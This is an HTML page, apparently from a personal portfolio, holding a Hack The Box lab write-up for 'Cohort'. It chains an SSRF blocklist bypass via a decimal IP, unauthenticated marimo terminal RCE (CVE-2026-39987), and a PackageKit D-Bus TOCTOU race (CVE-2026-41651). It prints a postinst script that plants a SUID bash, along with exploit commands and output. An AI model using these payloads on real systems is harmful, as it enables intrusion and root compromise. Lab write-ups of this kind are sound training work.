@@ -1,0 +1,271 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+    <title>HTB — Cohort — Charnyl Adaro</title>
+    <meta name="description" content="Hack The Box Cohort writeup by Charnyl Adaro — Easy, Linux. Sanitized full-box walkthrough." />
+    <meta property="og:type" content="article" />
+    <meta property="og:title" content="HTB — Cohort — HTB Writeup" />
+    <meta property="og:description" content="Cohort — Easy Linux. Full sanitized walkthrough." />
+    <meta property="og:url" content="https://charnyladaro.github.io/portfolio/writeups/cohort.html" />
+    <meta property="og:image" content="https://charnyladaro.github.io/portfolio/assets/profile-pic.png" />
+    <link rel="icon" type="image/png" href="../assets/cha-logo.png" />
+    <link rel="stylesheet" href="../style.css" />
+    <link rel="stylesheet" href="../assets/pygments.css" />
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css" />
+</head>
+<body>
+    <a href="#main" class="skip-link">Skip to content</a>
+
+    <nav class="navbar" aria-label="Main navigation">
+        <div class="container nav-inner">
+            <a href="../index.html" class="logo" aria-label="Charnyl Adaro — home">
+                <span class="logo-mark">&gt;_</span>
+                <span class="logo-name">charnyl<span class="logo-dim">.adaro</span></span>
+            </a>
+            <ul class="nav-links" id="navLinks">
+                <li><a href="../index.html#about" class="nav-link">about</a></li>
+                <li><a href="../index.html#skills" class="nav-link">skills</a></li>
+                <li><a href="../index.html#experience" class="nav-link">experience</a></li>
+                <li><a href="../writeups.html" class="nav-link active">writeups</a></li>
+                <li><a href="../index.html#certifications" class="nav-link">certs</a></li>
+                <li><a href="../index.html#contact" class="nav-link">contact</a></li>
+                <li><a href="../index.html#contact" class="nav-cta">hire me</a></li>
+            </ul>
+            <button class="hamburger" id="hamburger" type="button" aria-label="Toggle navigation menu" aria-expanded="false" aria-controls="navLinks">
+                <span></span>
+                <span></span>
+                <span></span>
+            </button>
+        </div>
+    </nav>
+
+    <main id="main">
+        <header class="writeup-hero">
+            <div class="container">
+                <div class="breadcrumb">
+                    <a href="../index.html">~</a><span>/</span><a href="../writeups.html">writeups</a><span>/</span>cohort
+                </div>
+                <div class="writeup-meta">
+                    <span class="badge badge--easy">Easy</span>
+                    <span class="badge badge--os">Linux</span>
+                    <span class="badge">Season 11</span>
+                    <span class="sep">·</span>
+                    <span class="meta-item"><i class="far fa-calendar"></i> 24 Oct 2026</span>
+                    <span class="sep">·</span>
+                    <span class="meta-item"><i class="fas fa-flag-checkered"></i> user + root</span>
+                </div>
+                <h1>HTB — Cohort</h1>
+                <div class="wc-tags"><span class="tag">SSRF</span><span class="tag">CVE-2026-39987</span><span class="tag">marimo</span><span class="tag">PackageKit</span><span class="tag">TOCTOU</span></div>
+
+                <div class="chain-box">
+                    <div class="chain-label">attack chain</div>
+                    <p>SSRF blocklist bypass with a decimal IP → hidden marimo virtual host → pre-auth terminal RCE (CVE-2026-39987) → PackageKit D-Bus TOCTOU to root (CVE-2026-41651).</p>
+                </div>
+
+                <div class="notice">
+                    <i class="fas fa-triangle-exclamation"></i>
+                    <div>
+                        <strong>Sanitized + spoiler warning.</strong>
+                        Every flag, password, hash, token, and key in this writeup has been redacted.
+                        These machines may still be active on Hack The Box — if you are currently
+                        working on one, close this page and come back after you've owned it.
+                    </div>
+                </div>
+            </div>
+        </header>
+
+        <div class="container writeup-layout">
+            <aside class="writeup-aside">
+                <div class="toc-sticky">
+                    <details class="toc-box" open>
+                        <summary>// on_this_page</summary>
+                        <div class="toc">
+<ul>
+<li><a href="#1-enumeration-summary">1. Enumeration summary</a></li>
+<li><a href="#2-foothold-step-by-step">2. Foothold — step by step</a><ul>
+<li><a href="#21-the-blocker">2.1 The blocker</a></li>
+<li><a href="#22-breakthrough-ssrf-as-read-oracle-to-leak-the-hidden-vhost">2.2 Breakthrough — SSRF as READ ORACLE to leak the hidden vhost</a></li>
+<li><a href="#23-marimo-terminal-rce-cve-2026-39987">2.3 marimo terminal RCE (CVE-2026-39987)</a></li>
+<li><a href="#24-working-exploit-client">2.4 Working exploit client</a></li>
+<li><a href="#25-user-flag">2.5 User flag</a></li>
+</ul>
+</li>
+<li><a href="#3-privilege-escalation-root-via-packagekit-toctou-cve-2026-41651">3. Privilege escalation — root via PackageKit TOCTOU (CVE-2026-41651) ✅</a><ul>
+<li><a href="#31-the-vulnerability">3.1 The vulnerability</a></li>
+<li><a href="#32-exploit-steps">3.2 Exploit steps</a></li>
+<li><a href="#33-forensic-confirmation-own-process-watcher-armed-while-root-was-idle">3.3 Forensic confirmation (own process watcher, armed while root was idle)</a></li>
+<li><a href="#34-dead-ends-explored-earlier-keep-for-reference">3.4 Dead ends explored earlier (keep for reference)</a></li>
+</ul>
+</li>
+<li><a href="#4-key-lessons-learned">4. Key lessons learned</a></li>
+<li><a href="#5-artifacts">5. Artifacts</a></li>
+</ul>
+</div>
+
+                    </details>
+                    <p class="aside-note">
+                        source: Hack The Box lab · authorized testing only<br />
+                        flags + credentials redacted
+                    </p>
+                </div>
+            </aside>
+
+            <article class="prose">
+                <p><strong>Status:</strong> ✅ Fully owned (user + root).
+<strong>Access:</strong> Foothold shell as <code>marimo</code> via marimo notebook terminal RCE (CVE-2026-39987) → root via PackageKit D-Bus TOCTOU (CVE-2026-41651).</p>
+<p><strong>Flags (this instance — HTB flags are per-instance; earlier captures are stale):</strong>
+- <code>user.txt</code> = <code>HTB{user_flag_redacted}</code> (<code>/home/marimo/user.txt</code>)
+- <code>root.txt</code> = <code>HTB{root_flag_redacted}</code> (<code>/root/root.txt</code>)</p>
+<blockquote>
+<p>Old-instance user flag <code>HTB{old_instance_flag_redacted}</code> no longer matches after reset.</p>
+</blockquote>
+<hr />
+<h2 id="1-enumeration-summary">1. Enumeration summary</h2>
+<ul>
+<li>Web app <code>https://cohort.htb</code> exposes a source-validation API: <code>POST /api/validate</code>.</li>
+<li>The validator runs as <code>insights</code> and performs an <strong>SSRF</strong>: fetches a user URL with Python <code>urllib.request.urlopen</code> (GET only).</li>
+<li>Loopback blocked by literal string match only: <code>localhost</code>, <code>127.0.0.1</code>, <code>::1</code>, <code>0:0:0:0:0:0:0:1</code> (+ <code>.localhost</code> suffix).</li>
+<li>Internal marimo notebook server on <code>127.0.0.1:8888</code> in <strong>EDIT mode</strong>, reverse-proxied by nginx behind a hidden vhost.</li>
+</ul>
+<hr />
+<h2 id="2-foothold-step-by-step">2. Foothold — step by step</h2>
+<h3 id="21-the-blocker">2.1 The blocker</h3>
+<p>SSRF is GET-only; marimo RCE (CVE-2026-39987) is on a WebSocket endpoint (<code>/terminal/ws</code>) needing an HTTP Upgrade. urllib can't upgrade/CRLF/post → SSRF can't be bridged directly (no file/gopher/ftp-to-HTTP, GET to WS routes = 404).</p>
+<h3 id="22-breakthrough-ssrf-as-read-oracle-to-leak-the-hidden-vhost">2.2 Breakthrough — SSRF as READ ORACLE to leak the hidden vhost</h3>
+<ol>
+<li>Bypass loopback filter with <strong>decimal IP</strong> (<code>2130706433</code> == <code>127.0.0.1</code>).</li>
+<li>Point SSRF at internal nginx default server <code>/status</code>:</li>
+</ol>
+<p><code># body sent to POST https://cohort.htb/api/validate
+   url = http://2130706433:80/status</code></p>
+<ol start="3">
+<li><code>/status</code> leaks the vhost:</li>
+</ol>
+<p><code>nb-1be3782a8afd3ad5.cohort.htb  -&gt;  proxy_pass 127.0.0.1:8888  (WebSocket proxy enabled)</code></p>
+<blockquote>
+<p>NOTE (corrected): the <code>nb-&lt;hash&gt;</code> label is <strong>static</strong> — it was identical after a machine reset and IP change. Only the box IP changes on reset.</p>
+</blockquote>
+<h3 id="23-marimo-terminal-rce-cve-2026-39987">2.3 marimo terminal RCE (CVE-2026-39987)</h3>
+<p>marimo 0.20.4 runs as:</p>
+<div class="highlight"><pre><span></span><code>marimo edit /home/marimo/notebooks/retention.py --headless --host 127.0.0.1 -p 8888 \
+       --token --token-password [REDACTED] --skip-update-check --no-sandbox
+</code></pre></div>
+
+<p>EDIT mode <code>/terminal/ws</code> performs <strong>no token/auth check</strong> → real WebSocket through nginx (TLS, right Host) = bash PTY as <code>marimo</code>:</p>
+<div class="highlight"><pre><span></span><code>wss://nb-1be3782a8afd3ad5.cohort.htb/terminal/ws
+--resolve nb-1be3782a8afd3ad5.cohort.htb:443:10.129.7.94
+</code></pre></div>
+
+<h3 id="24-working-exploit-client">2.4 Working exploit client</h3>
+<p><code>exploits/ws_exec.py</code> (Python <code>websockets</code>; env-overridable <code>TARGET_IP</code>/<code>NB_HOST</code>):</p>
+<div class="highlight"><pre><span></span><code>python3 exploits/ws_exec.py &quot;id&quot;
+</code></pre></div>
+
+<h3 id="25-user-flag">2.5 User flag</h3>
+<div class="highlight"><pre><span></span><code>uid=1000(marimo) gid=1000(marimo) groups=1000(marimo)
+HTB{user_flag_redacted}
+</code></pre></div>
+
+<hr />
+<h2 id="3-privilege-escalation-root-via-packagekit-toctou-cve-2026-41651">3. Privilege escalation — root via PackageKit TOCTOU (CVE-2026-41651) ✅</h2>
+<h3 id="31-the-vulnerability">3.1 The vulnerability</h3>
+<p>The box ships <strong>PackageKit 1.2.8-2ubuntu1.2</strong>, left <strong>held / partially upgraded</strong> (<code>hi</code> in <code>dpkg -l</code>) — deliberately vulnerable to <strong>CVE-2026-41651</strong>:</p>
+<p>PackageKit's transaction backend checks the transaction <em>role/flags</em> in a GLib idle callback. Two async <code>InstallFiles</code> D-Bus calls issued on the <strong>same transaction</strong> can be raced:</p>
+<ol>
+<li><code>InstallFiles(SIMULATE=4)</code> — passes the polkit authorization check</li>
+<li><code>InstallFiles(NONE=0)</code> — carries the malicious <code>.deb</code> and executes <strong>without any auth check</strong> because the backend reads the batch in one idle cycle</li>
+</ol>
+<p><strong>Key detail:</strong> both calls must be written in <strong>one D-Bus flush</strong> — <code>python-dbus</code> serializes them (race lost); GIO's async <code>call()</code> + <code>flush_sync()</code> batches them (race won).</p>
+<h3 id="32-exploit-steps">3.2 Exploit steps</h3>
+<ol>
+<li>Build two valid debs: a dummy (for the SIMULATE call) and <code>payload.deb</code> whose <code>postinst</code> drops a SUID bash:</li>
+</ol>
+<p><code>sh
+   #!/bin/sh
+   cp /bin/bash /tmp/.suid_bash
+   chmod 4755 /tmp/.suid_bash</code></p>
+<ol start="2">
+<li>Upload <code>/tmp/dummy.deb</code>, <code>/tmp/payload.deb</code>, <code>/tmp/pkexp.py</code> as <code>marimo</code>.</li>
+<li>Run <code>python3 /tmp/pkexp.py</code> (needs <code>python3-gi</code>, present on box):</li>
+</ol>
+<p><code>[*] CVE-2026-41651 GIO exploit
+   [+] TxID: /2_cbcaebcc
+   [*] Racing: SIMULATE=4 -&gt; NONE=0 ...
+   [*] Polling for SUID bash (60s)...
+   ..
+   [+] SUCCESS: SUID bash at /tmp/.suid_bash</code></p>
+<ol start="4">
+<li>Root:</li>
+</ol>
+<p><code>/tmp/.suid_bash -p -c 'id'
+   uid=1000(marimo) gid=1000(marimo) euid=0(root) groups=1000(marimo)
+   /tmp/.suid_bash -p -c 'cat /root/root.txt'
+   HTB{root_flag_redacted}</code></p>
+<h3 id="33-forensic-confirmation-own-process-watcher-armed-while-root-was-idle">3.3 Forensic confirmation (own process watcher, armed while root was idle)</h3>
+<p><code>packagekitd</code> (root) was captured unpucking the payload:</p>
+<div class="highlight"><pre><span></span><code>07:39:48 [0] /usr/libexec/packagekitd
+07:39:49 [0] /usr/bin/dpkg --force-confdef --force-confold --status-fd 56 --no-triggers --unpack --auto-deconfigure /tmp/payload.deb
+</code></pre></div>
+
+<p>(Full capture: <code>loot/packagekit-evidence.txt</code>.)</p>
+<h3 id="34-dead-ends-explored-earlier-keep-for-reference">3.4 Dead ends explored earlier (keep for reference)</h3>
+<ul>
+<li><strong>OS/kernel:</strong> Ubuntu 24.04.4, 6.8.0-136 (patched). <code>marimo</code> only, no sudo/ssh keys/creds.</li>
+<li><strong>SUID/SGID/caps:</strong> all stock; nothing abusable.</li>
+<li><strong>Writable files:</strong> none root-owned. <code>/opt/marimo/venv</code> is marimo-owned (same service user → useless).</li>
+<li><strong>Monitoring stack (flavor, not exploitable):</strong> auditd + laurel + Sysmon-for-Linux 1.5.2 (pugixml — no XXE) + SysinternalsEBPF. Laurel label <code>/root/maint-*.sh</code> + empty <code>/var/backups/hygiene</code> suggested a hidden periodic root job; no trigger (cron/timer/path-unit) was found in readable places, and no <code>/tmp/tmp.*</code> artifacts appeared at <code>:03</code> boundaries when watched on a fresh boot. Treat as a <strong>rabbit hole</strong> — the intended path is PackageKit.</li>
+<li><strong><code>/usr/bin/sysmon</code>:</strong> group-root writable, but config lives in <code>/opt/sysmon</code> (0700) and reload needs root — dead end.</li>
+<li><strong>Apport</strong> active (<code>/var/crash</code> writable) — no auto-retrace path — dead end.</li>
+</ul>
+<hr />
+<h2 id="4-key-lessons-learned">4. Key lessons learned</h2>
+<ol>
+<li><strong>Never run high-rate process monitors (<code>pspy -pf</code>) on a host with Sysmon-for-Linux when syslog lives on <code>/</code> — it self-DoSes the disk</strong> and breaks the very monitoring you're trying to observe. (First-session killer.)</li>
+<li><strong>Enumerate installed-but-held packages early</strong> (<code>dpkg -l | grep -E '^h'</code>). A single held package (PackageKit) was the whole root path; classic usermode enumeration (SUID/caps/cron) says nothing about it.</li>
+<li><strong>When racing D-Bus, control the write boundaries</strong> — GIO <code>call()</code>+<code>flush_sync()</code> batches messages into one write; <code>python-dbus</code> flushes per call and loses the race.</li>
+<li><strong>HTB flags are per-instance.</strong> After a reset, re-read <code>user.txt</code>/<code>root.txt</code> — old captures are stale.</li>
+</ol>
+<hr />
+<h2 id="5-artifacts">5. Artifacts</h2>
+<ul>
+<li>Workspace: <code>~/htb/10.129.244.174/</code> (live log <code>README.md</code>, <code>loot/</code>, <code>exploits/</code>)</li>
+<li>Foothold client: <code>exploits/ws_exec.py</code></li>
+<li>Root exploit: <code>exploits/pkexp.py</code> (+ <code>exploits/pk/{dummy,payload}.deb</code>, <code>payload-postinst.sh</code>)</li>
+<li>Proof &amp; evidence: <code>loot/root_proof.txt</code>, <code>loot/packagekit-evidence.txt</code></li>
+<li>Root shell left at: <code>/tmp/.suid_bash -p</code> (until instance teardown)</li>
+</ul>
+
+                <div class="writeup-footer-nav">
+                    
+                <a href="autopilot.html" class="wp-nav-link prev">
+                    <span class="wp-dir">&larr; previous writeup</span>
+                    <span class="wp-name">HTB — Autopilot</span>
+                </a>
+                    
+                <a href="scaffold.html" class="wp-nav-link next">
+                    <span class="wp-dir">next writeup &rarr;</span>
+                    <span class="wp-name">HTB — Scaffold</span>
+                </a>
+                </div>
+            </article>
+        </div>
+    </main>
+
+    <footer class="footer">
+        <div class="container footer-inner">
+            <div class="footer-left">
+                &copy; <span id="year">2026</span> <strong>Charnyl Adaro</strong> · built with intent, no frameworks.
+            </div>
+            <div class="footer-socials">
+                <a href="https://linkedin.com/in/charnyladaro" target="_blank" rel="noopener noreferrer" aria-label="LinkedIn"><i class="fab fa-linkedin"></i></a>
+                <a href="https://github.com/charnyladaro" target="_blank" rel="noopener noreferrer" aria-label="GitHub"><i class="fab fa-github"></i></a>
+                <a href="mailto:charnyladaro@gmail.com" aria-label="Email"><i class="fas fa-envelope"></i></a>
+            </div>
+        </div>
+    </footer>
+
+    <script src="../script.js"></script>
+</body>
+</html>
